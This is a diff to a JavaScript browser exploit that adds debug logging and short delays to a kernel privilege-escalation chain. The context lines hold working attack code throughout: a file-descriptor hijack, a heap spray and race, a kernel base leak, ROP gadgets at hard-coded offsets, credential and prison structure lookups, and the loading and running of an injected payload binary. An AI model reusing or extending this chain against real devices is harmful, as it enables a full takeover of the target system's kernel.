@@ -992,6 +992,7 @@ function run(){
                   await wr64only(P+0x800n, 0x0000567800000000n);
                   await wr64only(P+0x808n, 0n);
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
+                  await new Promise(function(r){ setTimeout(r,60); });
                   var doRace=async function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
                     zR(DA,0x30); RW.write32(DA,1); RW.write32(DA+4n,idR);
@@ -1068,6 +1069,8 @@ function run(){
                       if(fsfd>=127n) break;
                     }
                     if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    plog("X1408S-FILLED","n="+sprayCalls.length+" last=0x"+fillLast.toString(16));
+                    await new Promise(function(r){ setTimeout(r,60); });
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
@@ -1084,6 +1087,8 @@ function run(){
                     }
                     postCalls.push({num:999,args:[],save:rig2.F+0x10n});
                     var rf=await doRace(idc++,raceCalls,postCalls,0.1,delayC,preCalls);
+                    try{ plog("X1408S-RACEDONE","rvCre=0x"+BigInt(rf.rvCre).toString(16)+" a8=0x"+BigInt(rf.a8).toString(16)+" a10=0x"+BigInt(rf.a10).toString(16)+" rvDel=0x"+BigInt(rf.rvDel).toString(16)+" rvDel2=0x"+BigInt(rf.rvDel2).toString(16)+" rvCre2=0x"+BigInt(rf.rvCre2).toString(16)+" rvHold=0x"+BigInt(rf.rvHold).toString(16)+" evH="+rf.evH+" dtC="+rf.dtC+" holdMs="+rf.holdMs+" w2Ms="+rf.w2Ms); }catch(e){ plog("X1408S-RACEDONE","err="+e); }
+                    await new Promise(function(r){ setTimeout(r,60); });
                     var acCanRetry=false, acAtt=0;
                     try{ acAtt=parseInt(sessionStorage.getItem("x1408s_try")||"0",10)||0; acCanRetry=true; }catch(e){}
                     var qBig=function(x){ return (typeof x==="bigint")?x:BigInt(x||0); };
@@ -1143,6 +1148,8 @@ function run(){
                     ;
                     if(qgs===0n && (qgv&0xffff)===0x5678){
                       ;
+                      plog("X1408S-WIN","qgs ok qgv=0x"+qgv.toString(16)+" qgl="+qgl);
+                      await new Promise(function(r){ setTimeout(r,60); });
                       try{ sessionStorage.removeItem("x1408s_try"); }catch(e){}
                       var qReadWord=function(a){
                         var wopts=[[0x1008n,4n],[0x1011n,0x6cn],[0x1012n,0x68n],[0x1013n,0x6an]];
@@ -1189,6 +1196,8 @@ function run(){
                         if(base!==0n){
                           var gPivot=base+0x002BEAD3n;
                           (async function(){
+                            plog("X1408S-K1","base=0x"+base.toString(16)+" gPivot=0x"+gPivot.toString(16));
+                            await new Promise(function(r){ setTimeout(r,60); });
                             var gPopRsp=base+0x155C20n, gDoreti=base+0x1C4160n;
                             var P0=0x4000n, F0=0x4200n, T=0x6040n, SK=0x5ff8n, S2=0x8000n;
                             var regs=["rbx","rbp","r12","r13","r14","r15"];
@@ -1295,6 +1304,8 @@ function run(){
                               ;
                               kvOk=(kvPop4===0x5d5f415en && (kvPop8&0xffn)===0xc3n && kvDor0===0x8c24848en && kvDor4===0x8e000000n);
                             }
+                            plog("X1408S-K2","planned="+planned+" kvOk="+kvOk+" "+olog);
+                            await new Promise(function(r){ setTimeout(r,60); });
                             if(planned && kvOk){
                               var POP_RDI=bse+0xf7adn, POP_RSI=bse+0xbe855n, POP_RCX=bse+0x13e4bn, POP_RDX=bse+0x181b00n, POP_RAX=bse+0x2ec83n, JMPRAX=bse+0x82n, POP_R8G=bse+0x1761991n;
                               var MRDI=bse+0x2b1b02en, G0=bse+0xc97433n, XORG=bse+0x5f54n, JRCX=bse+0x9c133n, MOVW=bse+0x4826c9n, WRG=bse+0x7f65n;
@@ -1304,6 +1315,8 @@ function run(){
                               var bz0=qReadDword(base+0x2BE1F0n), bz1=qReadDword(base+0x2BE1F4n), bzl=qReadDword(base+0x2BE216n);
                               ;
                               var ucred=0n, procAddr=0n, allp=0n, prison0=0n;
+                              plog("X1408S-K3","bz=0x"+bz0.toString(16)+",0x"+bz1.toString(16)+",0x"+bzl.toString(16));
+                              await new Promise(function(r){ setTimeout(r,60); });
                               if(bz0===0xe5894855n && bz1===0x49fa8949n && bzl===0x31f18948n){
                                 var qw=function(a){ var lo=qReadDword(a); if(lo===null) return null; var hi=qReadDword(a+4n); if(hi===null) return null; return (hi<<32n)|lo; };
                                 allp=qw(base+0x1B28538n);
@@ -1402,6 +1415,8 @@ function run(){
                                     var f1n=rq(fdOf+8n), f2n=rq(fdOf+16n);
                                     ;
                                   } else { ; }
+                                  plog("X1408S-K4","proc=0x"+procAddr.toString(16)+" fdOf=0x"+fdOf.toString(16)+" fixPtr="+(fixPtr?("0x"+fixPtr.toString(16)):"null"));
+                                  await new Promise(function(r){ setTimeout(r,60); });
                                   var gbk=window.__GOLDBIN;
                                   if(gbk && gbk.length>1000 && PAY!==0n){
                                     var gEntry=(5+(gbk[1]|(gbk[2]<<8)|(gbk[3]<<16)|(gbk[4]<<24)))>>>0;
@@ -1486,6 +1501,8 @@ function run(){
                                               }
                                               for(; cgi<gbk.length; cgi++) RW.view.setUint8(gpOff+cgi,gbk[cgi]);
                                               ;
+                                              plog("X1408S-K5","copied len="+gbk.length+" GP=0x"+GP.toString(16)+" PAY=0x"+PAY.toString(16)+" gIsGold="+gIsGold);
+                                              await new Promise(function(r){ setTimeout(r,60); });
                                               var LOWP=(gMapSize>0x200000n)?(PAY+0x3F0000n):(PAY+0x1D8000n);
                                               var lowOff=Number(LOWP-RW.base);
                                               var tstub=[0x48,0xb8,0x78,0x56,0x34,0x12,0x00,0x00,0x00,0x00,0x48,0xb9,0x90,0x6c,0x00,0x00,0x00,0x00,0x00,0x00,0x48,0x89,0x01,0x31,0xc0,0xc3];
@@ -1678,9 +1695,12 @@ function run(){
                                                       var mo=Number(PAY-RW.base)+0x101000;
                                                       for(var mi=0;mi<mb.length;mi++) RW.view.setUint8(mo+mi,mb[mi]);
                                                       ;
+                                                      plog("X1408S-K6","calling entry off=0x"+gEntryOff.toString(16)+" tf=0x"+TF(gEntryOff).toString(16));
+                                                      await new Promise(function(r){ setTimeout(r,60); });
                                                       var mr=qCallStub(STUB661,PAY+0x101000n,0n,0n,0n,0n);
                                                       RW.setWindow(PAY);
                                                       var mval=RW.view.getUint32(Number(PAY-RW.base)+0x102000,true);
+                                                      plog("X1408S-K7","payload returned mval=0x"+mval.toString(16)+" mr="+mr);
                                                       ;
                                                     } else { ; }
                                                   } else { ; }
